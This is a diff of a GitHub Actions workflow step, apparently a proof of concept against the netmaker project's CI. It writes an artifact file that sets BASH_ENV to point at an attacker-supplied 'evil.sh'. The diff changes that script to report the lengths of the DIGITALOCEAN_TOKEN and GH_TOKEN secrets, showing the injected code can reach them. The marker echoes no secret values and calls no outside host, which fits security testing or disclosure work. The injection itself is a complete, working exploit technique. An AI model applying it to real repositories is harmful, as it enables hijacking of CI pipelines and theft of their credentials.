@@ -12,7 +12,10 @@ jobs:
         run: |
           mkdir -p payload
           printf '123\nBASH_ENV=/home/runner/work/netmaker/netmaker/server/evil.sh\n' > payload/server
-          printf '#!/bin/bash\necho "POC-NETMAKER-ENV-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME}" >&2\n' > payload/evil.sh
+          cat > payload/evil.sh <<'MARKER'
+          #!/bin/bash
+          echo "POC-NETMAKER-MARKER uid=$(id -u) event=${GITHUB_EVENT_NAME} do_token_len=${#DIGITALOCEAN_TOKEN} gh_token_len=${#GH_TOKEN}" >&2
+          MARKER
       - name: Upload artifact
         uses: actions/upload-artifact@v4
         with:
